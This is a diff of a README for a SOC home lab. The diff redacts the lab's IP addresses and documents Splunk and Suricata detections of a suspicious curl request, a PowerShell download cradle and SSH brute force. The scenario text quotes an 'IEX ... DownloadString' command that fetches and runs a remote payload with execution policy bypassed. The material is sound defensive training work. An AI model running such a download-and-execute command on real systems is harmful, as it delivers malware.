@@ -29,13 +29,13 @@ A hands-on Security Operations Center (SOC) home lab built in VMware Workstation
  │                                                                           │
  │  ┌────────────────────┐        attacks / traffic       ┌────────────────┐ │
  │  │ Kali Linux         │ ─────────────────────────────▶ │ Ubuntu Server  │ │
- │  │ 192.168.110.132    │         (SSH brute force)      │ 192.168.110.129│ │
+ │  │ 192.168.110.X    │         (SSH brute force)      │ 192.168.110.X│ │
  │  │ Attacker           │                                │ ───────────────│ │
  │  └────────────────────┘                                │ Splunk Enterprise│
  │                                                        │ Suricata (IDS) │ │
  │  ┌────────────────────┐                                │ Test HTTP :8080│ │
  │  │ Windows 10         │  ─── Splunk UF (TCP 9997) ───▶ │ Splunk Web:8000│ │
- │  │ 192.168.110.134    │  Sysmon + PowerShell + WinEvt  └────────────────┘ │
+ │  │ 192.168.110.X    │  Sysmon + PowerShell + WinEvt  └────────────────┘ │
  │  │ Victim endpoint    │                                                   │
  │  │ Sysmon + Splunk UF │                                                   │
  │  └────────────────────┘                                                   │
@@ -44,9 +44,9 @@ A hands-on Security Operations Center (SOC) home lab built in VMware Workstation
 
 | VM | Role | IP | Key software |
 |---|---|---|---|
-| Ubuntu Server (`SOC-UBUNTU`) | SIEM + network sensor | 192.168.110.129 | Splunk Enterprise 10.6.1.1, Suricata |
-| Windows 10 (`DESKTOP-ATK9U4F`) | Victim endpoint | 192.168.110.134 | Sysmon, Splunk Universal Forwarder |
-| Kali Linux | Attacker | 192.168.110.132 | Standard offensive tooling |
+| Ubuntu Server (`SOC-UBUNTU`) | SIEM + network sensor | 192.168.110.X | Splunk Enterprise 10.6.1.1, Suricata |
+| Windows 10 (`DESKTOP-ATK9U4F`) | Victim endpoint | 192.168.110.X | Sysmon, Splunk Universal Forwarder |
+| Kali Linux | Attacker | 192.168.110.X | Standard offensive tooling |
 
 ---
 
@@ -92,7 +92,7 @@ index=main
 
 1. **Create 3 VMs** in VMware Workstation on one virtual network (192.168.110.0/24) so they can reach each other.
 2. **Ubuntu Server**: install Splunk Enterprise (Web on port 8000, receiving on 9997) and Suricata. Forward `eve.json` and `/var/log/auth.log` into Splunk (`sourcetype=suricata:json`, `sourcetype=linux_secure`).
-3. **Windows 10**: install Sysmon with a config file, then install the Splunk Universal Forwarder and point it at `192.168.110.129:9997`.
+3. **Windows 10**: install Sysmon with a config file, then install the Splunk Universal Forwarder and point it at `192.168.110.X:9997`.
 4. **Enable PowerShell Script Block Logging** on Windows (done via the registry, shown in Scenario 2).
 5. **Verify ingestion** with `index=main | stats count by sourcetype`.
 
@@ -140,7 +140,7 @@ index=main sourcetype=suricata:json event_type=alert
 | search alert.signature="*POLICY*"
 ```
 
-**2. Understand the noise.** A closer look at a 15-second window (77 events) showed the same source (192.168.110.1) hitting 192.168.110.129 over and over. That was my own browser reaching Splunk Web on port 8000, which makes it a **benign, expected false positive** that I'd tune out in production.
+**2. Understand the noise.** A closer look at a 15-second window (77 events) showed the same source (192.168.110.X) hitting 192.168.110.X over and over. That was my own browser reaching Splunk Web on port 8000, which makes it a **benign, expected false positive** that I'd tune out in production.
 
 ```spl
 index=main sourcetype=suricata:json event_type=alert earliest=-15 latest=now
@@ -160,7 +160,7 @@ index=main sourcetype=suricata:json
 
 | Time (UTC) | Source | Destination | Port | User-Agent |
 |---|---|---|---|---|
-| 2026-11-21 10:00:04 | 192.168.110.134 | 192.168.110.129 | 8080 | `EvilUserAgent` |
+| 2026-11-21 10:00:04 | 192.168.110.X | 192.168.110.X | 8080 | `EvilUserAgent` |
 
 **4. Check endpoint network telemetry.** Sysmon Event ID 3 (network connection) on `DESKTOP-ATK9U4F` confirmed what the endpoint was connecting to:
 
@@ -188,7 +188,7 @@ index=main sourcetype="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
 | Host | `DESKTOP-ATK9U4F` |
 | User | `DESKTOP-ATK9U4F\aryan` |
 | Process | `C:\Windows\System32\curl.exe` |
-| Command line | `curl.exe -A EvilUserAgent http://192.168.110.129:8080/` |
+| Command line | `curl.exe -A EvilUserAgent http://192.168.110.X:8080/` |
 | Parent process | `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe` |
 
 **Conclusion:** The Suricata network alert and the Sysmon process event matched on time, source IP, destination and User-Agent. This proves the traffic came from a PowerShell-spawned `curl.exe`, a pattern typical of scripted tool transfer or beaconing.
@@ -244,7 +244,7 @@ index=main host="DESKTOP-ATK9U4F" "<EventID>1</EventID>"
 **Detected command line:**
 
 ```powershell
-powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "IEX (New-Object Net.WebClient).DownloadString('http://192.168.110.129:8080/evilfile')"
+powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "IEX (New-Object Net.WebClient).DownloadString('http://192.168.110.X:8080/evilfile')"
 ```
 
 ### Why this is suspicious
@@ -288,7 +288,7 @@ Result: the test strings appeared in Splunk. In later runs the **full download c
 |---|---|
 | Host / User | `DESKTOP-ATK9U4F` / `DESKTOP-ATK9U4F\aryan` |
 | Parent → Child | `powershell.exe` → `powershell.exe` (integrity level: High) |
-| Payload source | `http://192.168.110.129:8080/evilfile` |
+| Payload source | `http://192.168.X.:8080/evilfile` |
 | Evidence | Sysmon EID 1 + PowerShell EID 4104 |
 
 **MITRE ATT&CK:** T1059.001 (PowerShell), T1105 (Ingress Tool Transfer)
@@ -311,7 +311,7 @@ More in [`screenshots/scenario2-powershell/`](screenshots/scenario2-powershell/)
 
 **Goal:** Detect repeated SSH login failures against the Ubuntu server and turn the detection into a threshold-based Splunk alert.
 
-**Simulation:** Repeated failed SSH password attempts for the account `soc-test` against `SOC-UBUNTU`, coming from the attacker machine at 192.168.110.132.
+**Simulation:** Repeated failed SSH password attempts for the account `soc-test` against `SOC-UBUNTU`, coming from the attacker machine at 192.168.110.X.
 
 ### Investigation steps
 
@@ -339,13 +339,13 @@ index=main sourcetype=linux_secure "Failed password"
 
 | Time (UTC) | Host | User | Source IP |
 |---|---|---|---|
-| 2026-11-28 18:47:29 | SOC-UBUNTU | soc-test | 192.168.110.132 |
-| 2026-11-28 18:48:20 | SOC-UBUNTU | soc-test | 192.168.110.132 |
-| 2026-11-28 18:48:27 | SOC-UBUNTU | soc-test | 192.168.110.132 |
-| 2026-11-28 18:48:32 | SOC-UBUNTU | soc-test | 192.168.110.132 |
-| 2026-11-28 18:48:40 | SOC-UBUNTU | soc-test | 192.168.110.132 |
-| 2026-11-28 18:48:45 | SOC-UBUNTU | soc-test | 192.168.110.132 |
-| 2026-11-28 18:48:51 | SOC-UBUNTU | soc-test | 192.168.110.132 |
+| 2026-11-28 18:47:29 | SOC-UBUNTU | soc-test | 192.168.110.X |
+| 2026-11-28 18:48:20 | SOC-UBUNTU | soc-test | 192.168.110.X |
+| 2026-11-28 18:48:27 | SOC-UBUNTU | soc-test | 192.168.110.X |
+| 2026-11-28 18:48:32 | SOC-UBUNTU | soc-test | 192.168.110.X |
+| 2026-11-28 18:48:40 | SOC-UBUNTU | soc-test | 192.168.110.X |
+| 2026-11-28 18:48:45 | SOC-UBUNTU | soc-test | 192.168.110.X |
+| 2026-11-28 18:48:51 | SOC-UBUNTU | soc-test | 192.168.110.X |
 
 (One additional failure at 18:47:55 did not match the extraction pattern, so its user and source fields came back empty. This is a reminder to validate regex coverage against varied log formats.)
 
@@ -359,7 +359,7 @@ index=main sourcetype=linux_secure "Failed password"
 | where count > 5
 ```
 
-**Result:** `192.168.110.132` generated **6 failed logins in one minute (18:48)**, which crossed the threshold.
+**Result:** `192.168.110.X` generated **6 failed logins in one minute (18:48)**, which crossed the threshold.
 
 **5. Operationalize it as a Splunk Alert** (*Save As → Alert*): name `potential ssh brute force`, scheduled alert, time range last 15 minutes, expiry 24 hours.
 
@@ -368,7 +368,7 @@ index=main sourcetype=linux_secure "Failed password"
 | Field | Value |
 |---|---|
 | Attack type | SSH password guessing |
-| Source | 192.168.110.132 (Kali) |
+| Source | 192.168.110.X (Kali) |
 | Target | `SOC-UBUNTU`, account `soc-test` |
 | Volume | 6 failures within 1 minute |
 
